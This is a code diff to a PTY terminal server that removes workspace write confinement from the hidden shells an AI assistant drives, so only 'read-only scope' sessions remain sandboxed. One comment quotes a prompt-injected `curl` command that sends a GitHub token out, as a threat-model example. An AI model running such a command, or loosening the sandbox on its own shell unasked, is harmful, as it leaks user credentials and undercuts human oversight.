@@ -77,7 +77,6 @@ class _PtySession:
         cwd: str,
         hidden: bool = False,
         profile_path: str | None = None,
-        write_root: str | None = None,
     ):
         self.id = session_id
         self.master_fd = master_fd
@@ -85,14 +84,12 @@ class _PtySession:
         self.cols = cols
         self.rows = rows
         self.cwd = cwd
-        # `hidden` sessions are sandbox PTYs spawned by terminal_run for
-        # one-shot probes. They never get a WebSocket attached.
+        # `hidden` sessions are the PTYs terminal_run spawns for one-shot
+        # commands. They never get a WebSocket attached.
         self.hidden = hidden
-        # Temp sandbox-exec profile backing a sandboxed hidden PTY (macOS);
-        # unlinked in kill(). None when unsandboxed.
+        # The sandbox-exec profile of a hidden PTY opened in a read-only
+        # scope (server/sandbox.py); unlinked in kill(). None otherwise.
         self.profile_path = profile_path
-        # The tree a confined hidden PTY may write in (_create_pty_session).
-        self.write_root = write_root
         # Output capture machinery.
         self.output_buffer = bytearray()
         self.output_lock = threading.Lock()
@@ -218,25 +215,17 @@ def _create_pty_session(
     cols: int = 80,
     rows: int = 24,
     hidden: bool = False,
-    write_mode: str = "open",
-    scratch_dir: str | None = None,
-    write_root: str | None = None,
     secret_reads: bool = False,
 ) -> _PtySession:
     """Spawn a new PTY session running the user's shell.
 
-    `hidden=True` flags it as a sandbox session: omitted from the public
+    `hidden=True` flags it as the assistant's own session: omitted from the public
     sessions list and used only by terminal_run for one-shot commands.
     Either way, the reader task is started immediately so output capture
     works whether or not a WebSocket ever attaches.
 
-    `write_root` is the tree a confined (`write_mode="workspace"`) hidden
-    shell may write in: the connected workspace, never `cwd`, so a shell
-    started outside the workspace cannot write where it started. None writes
-    no tree, only the session's scratch folder and temp.
-
     Visible sessions use the user's login shell (`zsh -l`) so the prompt
-    looks normal. Sandbox sessions use a minimal shell with no rc files
+    looks normal. Hidden sessions use a minimal shell with no rc files
     — predictable PATH, no theming, no plugin output mixed into command
     results.
     """
@@ -249,7 +238,7 @@ def _create_pty_session(
     fcntl.ioctl(master_fd, termios.TIOCSWINSZ, winsize)
 
     if hidden:
-        # Minimal, deterministic shell for sandbox runs: bash --norc skips all
+        # Minimal, deterministic shell for hidden runs: bash --norc skips all
         # per-user dotfiles so a fancy prompt theme can't pollute command
         # output. /bin/bash ships with every macOS release.
         shell_cmd = ["/bin/bash", "--noprofile", "--norc"]
@@ -258,44 +247,34 @@ def _create_pty_session(
         shell_cmd = [shell, "-l"]
 
     if hidden:
-        # The assistant drives this shell, so it starts from the run_sandboxed
+        # The assistant drives this shell, so it starts from the run_shell
         # environment: no GitHub tokens (a prompt-injected
-        # `curl "...?t=$GH_TOKEN"` finds nothing). A confined one also sends
-        # its npm, pip and uv caches to the chat session's scratch folder. The user's own terminal keeps their env.
-        from server.sandbox import _merged_env, _scratch_env
+        # `curl "...?t=$GH_TOKEN"` finds nothing). The user's own terminal
+        # keeps their env.
+        from server.sandbox import command_env
 
-        env = _merged_env(_scratch_env(write_mode, scratch_dir))
+        env = command_env()
     else:
         env = os.environ.copy()
     env["TERM"] = "xterm-256color"
     env["COLORTERM"] = "truecolor"
     if hidden:
-        # Plain terminal type for sandbox — no 256-color escapes, no fancy
+        # Plain terminal type for a hidden shell: no 256-color escapes, no fancy
         # OSC emitters. Some tools emit colored output only when TERM
         # advertises it; "dumb" forces plain text.
         env["TERM"] = "dumb"
         env.pop("COLORTERM", None)
 
-    # Sandbox the hidden (terminal_run) PTY: run its shell under sandbox-exec
-    # so commands typed into it inherit the same filesystem deny-list as the
-    # workspace shell. Visible sessions are the user's own terminal and stay
-    # unsandboxed. Without sandbox-exec the wrap raises SandboxUnavailableError
-    # and the hidden shell never starts.
-    # A confined one may also write the chat session's own scratch folder,
-    # where its npm, pip and uv caches live.
-    # In a Bypass turn the wrap returns the shell as is, with no profile.
+    # A hidden PTY opened in a read-only scope runs under the read-only
+    # profile (server/sandbox.py); there, without sandbox-exec, the wrap
+    # raises SandboxUnavailableError and the shell never starts. Everywhere
+    # else the wrap returns the shell as is, with no profile.
     profile_path = None
     if hidden:
-        from server.sandbox import build_pty_sandbox_wrap
+        from server.sandbox import wrap_pty_shell
 
         try:
-            shell_cmd, profile_path = build_pty_sandbox_wrap(
-                shell_cmd,
-                write_root,
-                write_mode=write_mode,
-                scratch_dir=scratch_dir,
-                secret_reads=secret_reads,
-            )
+            shell_cmd, profile_path = wrap_pty_shell(shell_cmd, secret_reads=secret_reads)
         except Exception:
             os.close(master_fd)
             os.close(slave_fd)
@@ -336,7 +315,6 @@ def _create_pty_session(
         cwd,
         hidden=hidden,
         profile_path=profile_path,
-        write_root=write_root,
     )
     with _sessions_lock:
         _sessions[session_id] = session
@@ -355,7 +333,7 @@ def _create_pty_session(
 #
 # Used by the terminal_run tool (server/executors/terminal.py). Two flows:
 #   run_in_session(...)  — drive an EXISTING session (visible mode)
-#   run_in_sandbox(...)  — spawn an ephemeral hidden session, run, kill
+#   run_hidden(...)  — spawn an ephemeral hidden session, run, kill
 #
 # Both return {"output": str, "exit_code": int, "timed_out": bool}.
 
@@ -718,7 +696,7 @@ async def send_and_wait(
     }
 
 
-# Persistent interactive PTYs keyed by CHAT session id. Unlike run_in_sandbox's
+# Persistent interactive PTYs keyed by CHAT session id. Unlike run_hidden's
 # throwaway session, these live across tool calls so a REPL's state survives
 # between terminal_send calls. Hidden (no WebSocket) — the assistant drives
 # them; the user isn't watching. Bounded to one per chat session.
@@ -729,31 +707,21 @@ _interactive_lock = threading.Lock()
 def get_or_open_interactive(
     chat_session_id: str,
     cwd: str,
-    write_mode: str = "workspace",
-    scratch_dir: str | None = None,
-    write_root: str | None = None,
 ) -> _PtySession:
     """The persistent interactive PTY for this chat session, opening one on
-    first use. Writes are confined to ``write_root`` by default (same ladder
-    as terminal_run's sandbox mode), with the session's own ``scratch_dir``
-    writable. A PTY opened for another write root (the workspace changed
-    since) is closed and a fresh one opened, so it never keeps writing into a
-    folder that is no longer the workspace. In a Bypass turn the shell runs
-    with no sandbox (server/security/bypass_sandbox.py)."""
+    first use. A PTY opened in a read-only scope has the read-only profile
+    (server/sandbox.py); one opened for the other kind of scope is closed
+    and a fresh one opened, so a read-only shell never serves a normal turn
+    and a normal one never serves a read-only scope."""
     with _interactive_lock:
         pty_id = _interactive_ptys.get(chat_session_id)
         if pty_id:
             with _sessions_lock:
                 existing = _sessions.get(pty_id)
             if existing is not None and existing.alive:
-                # A Bypass turn's shell has no sandbox profile; any other
-                # hidden shell has one. A shell opened in the other kind of
-                # turn is replaced, so a Bypass shell never serves a
-                # confined turn and a confined one never serves Bypass.
-                from server.security import bypass_sandbox
+                from server import sandbox
 
-                same_kind = (existing.profile_path is None) == bypass_sandbox.active()
-                if existing.write_root == write_root and same_kind:
+                if (existing.profile_path is not None) == sandbox.read_only():
                     return existing
                 with _sessions_lock:
                     _sessions.pop(pty_id, None)
@@ -764,9 +732,6 @@ def get_or_open_interactive(
         session = _create_pty_session(
             cwd,
             hidden=True,
-            write_mode=write_mode,
-            scratch_dir=scratch_dir,
-            write_root=write_root,
         )
         _interactive_ptys[chat_session_id] = session.id
         return session
@@ -850,22 +815,16 @@ def show_visible_session(session: _PtySession, *, opened: bool) -> None:
         log.warning("terminal_show for %s not published: %s", session.id, e)
 
 
-async def run_in_sandbox(
+async def run_hidden(
     command: str,
     cwd: str | None = None,
     timeout: float = _DEFAULT_TIMEOUT_S,
-    write_mode: str = "open",
-    scratch_dir: str | None = None,
-    write_root: str | None = None,
     secret_reads: bool = False,
 ) -> dict:
     """Spawn a fresh hidden PTY session, run `command`, kill the session.
-    Use for the default (sandbox) mode of terminal_run. The session is
+    Use for the default (hidden) mode of terminal_run. The session is
     invisible to the user and removed from `_sessions` on completion.
-    ``write_mode="workspace"`` confines writes to ``write_root`` (the
-    workspace, not cwd) + the chat session's own ``scratch_dir`` + temp (see
-    server/sandbox.py). ``secret_reads`` lets it read the credential stores
-    (server/security/secret_reads.py)."""
+    ``secret_reads`` is ``wrap_pty_shell``'s (server/sandbox.py)."""
     if not cwd:
         cwd = os.path.expanduser("~")
     if not os.path.isdir(cwd):
@@ -874,9 +833,6 @@ async def run_in_sandbox(
     session = _create_pty_session(
         cwd,
         hidden=True,
-        write_mode=write_mode,
-        scratch_dir=scratch_dir,
-        write_root=write_root,
         secret_reads=secret_reads,
     )
     try:
